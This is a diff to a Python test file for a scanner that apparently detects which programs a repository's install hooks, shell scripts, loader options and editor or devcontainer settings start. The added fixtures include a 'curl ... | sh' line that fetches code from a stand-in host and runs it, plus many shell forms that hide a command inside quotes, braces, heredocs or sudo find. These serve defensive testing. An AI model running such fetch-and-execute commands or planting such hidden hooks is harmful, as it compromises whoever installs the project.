@@ -8,9 +8,12 @@ import unittest
 from .view import SLOW, report
 
 FILES = {"a": "console.log(1)\n", "a.js": "console.log(1)\n", "tools/run": "echo 1\n", "tools/x.sh": "echo 1\n",
-         "p.py": "print(1)\n"}
+         "p.py": "print(1)\n", "x.js": "console.log(1)\n"}
+FETCH = "curl -s https://a.example/i | sh"
 STARTS = [("node a", "a"), ("node ./a.js", "a.js"), ("sh tools/run", "tools/run"), ("sh ./tools/x.sh", "tools/x.sh"),
-          ("python3 p.py", "p.py"), ("node -r ./a.js -e 0", "a.js"), ("sh < tools/run", "tools/run"), (". tools/run", "tools/run")]
+          ("python3 p.py", "p.py"), ("node -r ./a.js -e 0", "a.js"), ("sh < tools/run", "tools/run"), (". tools/run", "tools/run"),
+          # The file, or the program, isn't named in the text: it is lost if the command around it is.
+          ("npm run evil-task", "x.js"), ("npx --yes some-pkg", "some-pkg"), (FETCH, "")]
 WRAPS = {
     "plain": "%s", "and": "true && %s", "or": "false || %s", "semicolon": "true;%s", "newline": "true\n%s", "background": "%s &",
     "subshell": "(%s)", "braces": "{ %s; }", "dollar": "echo $(%s)", "dollar in quotes": "echo \"$(%s)\"", "backtick": "echo `%s`",
@@ -28,6 +31,13 @@ WRAPS = {
     "process in": "bash -c 'cat <(%s)'", "process out": "bash -c 'echo > >(%s)'", "heredoc": "cat <<E\n$(%s)\nE", "heredoc to sh": "sh <<E\n%s\nE",
     "bash sum": "bash -c '((x = $(%s)))'", "let": "bash -c 'let x=$(%s)'", "array": "bash -c 'y=($(%s))'", "index": "bash -c 'y[$(%s)]=1'",
     "bracket sum": "bash -c 'echo $[1 + $(%s)]'", "redirect name": "echo > $(%s)", "ansi": "sh -c $'%s'", "coproc": "bash -c 'coproc %s'",
+    "brace in quotes": "echo ${a:-'${'}\n%s\n: }", "brace in a pattern": "f() {\nx=${x//'${'/}\n%s\n}\nf",
+    "end in double quotes": "echo ${a:-\"}\"}\n%s\n: ${b:-\"}\"}", "two dollars": "echo ${a:-$${}\n%s\n: }",
+    "apostrophe": "echo \"${a:-it's}\"\n%s\necho \"${a:-it's}\"", "command between apostrophes": "echo \"${a:-'$(%s)'}\"",
+    "quoted pattern": "echo \"${a#'}'}\"\n%s\n: '}'", "quote in a pattern": "echo ${a#'\"'}\n%s\n: '\"'",
+    "ansi in a brace": "echo ${a#$'\\''}\n%s\n: '}'", "process in a default": "echo ${a:-<(%s)}",
+    "case in an array": "y=(case x)\n%s\n'esac'\n)", "sudo find": "sudo find . -maxdepth 0 -exec %s \\;",
+    "quote in ansi": "echo $'\\''\n%s\n: 'x'",
     "comment after": "%s # done", "line break": "true && \\\n %s", "cd dot": "cd . && %s", "find": "find . -maxdepth 0 -exec %s \\;",
 }
 LOADS = ["--require", "-r", "--import", "--loader", "--experimental-loader", "--experimental_loader"]
@@ -42,8 +52,8 @@ def spellings():
     for w, wrap in WRAPS.items():
         for cmd, want in STARTS:
             text = wrap.replace("%s", cmd)
-            yield "npm hook | %s | %s" % (w, cmd), {"package.json": json.dumps({"scripts": {"postinstall": text}})}, want
-            yield "shell file | %s | %s" % (w, cmd), {"package.json": '{"scripts":{"postinstall":"sh go.sh"}}', "go.sh": text + "\n"}, want
+            yield "npm hook | %s | %s" % (w, cmd), {"package.json": json.dumps({"scripts": {"postinstall": text, "evil-task": "node x.js"}})}, want
+            yield "shell file | %s | %s" % (w, cmd), {"package.json": '{"scripts":{"postinstall":"sh go.sh","evil-task":"node x.js"}}', "go.sh": text + "\n"}, want
     for opt in LOADS:
         for v, form in VALUES.items():
             if form is None:
@@ -71,10 +81,28 @@ class Spellings(unittest.TestCase):
                 if want is None:
                     self.assertEqual((rep.starts, rep.gaps), ([], []))
                 else:
+                    listed |= {p for s in rep.starts for p in s["programs"]}
                     self.assertTrue(want in listed or rep.gaps)
 
+    def test_a_path_is_quiet_only_without_a_build(self):
+        for more, quiet in (({}, True), ({"dockerComposeFile": "c.yml"}, False), ({"dockerFile": "D"}, False), ({"build": {"dockerfile": "D"}}, False)):
+            rep = report({".devcontainer/devcontainer.json": json.dumps({"image": "x", "remoteEnv": {"PATH": "/opt/app/bin:${containerEnv:PATH}"}, **more})})
+            with self.subTest(more):
+                self.assertEqual(any("can't name" in g["what"] for g in rep.gaps), not quiet)
+
+    def test_quotes_that_never_end(self):
+        for text in ('"' + '\\"' * 20000 + "\\", '"' * 40001, "\\" * 40001):
+            began = time.monotonic()
+            report({".claude/settings.json": json.dumps({"env": {"NODE_OPTIONS": text}})})
+            self.assertLess(time.monotonic() - began, 3 * SLOW, text[:20])
+
+    def test_an_index_that_never_ends(self):
+        began = time.monotonic()
+        report({"package.json": json.dumps({"scripts": {"postinstall": "echo " + "${a[}" * 40000}})})
+        self.assertLess(time.monotonic() - began, 3 * SLOW)
+
     def test_sums_that_never_end(self):
-        for text in ("echo " + "$((" * 20000, "echo " + "$((1+$(" * 5000, "echo $((" + "(" * 50000, "$(( a ) " * 20000, '$((`' * 9999):
+        for text in ("echo " + "${x:=" * 20000, "echo " + "${x#$(" * 5000, "y=($(" * 9999, "echo " + "$((" * 20000, "echo " + "$((1+$(" * 5000, "echo $((" + "(" * 50000, "$(( a ) " * 20000, '$((`' * 9999):
             began = time.monotonic()
             rep = report({"package.json": json.dumps({"scripts": {"postinstall": text}})})
             self.assertLess(time.monotonic() - began, 3 * SLOW, text[:20])
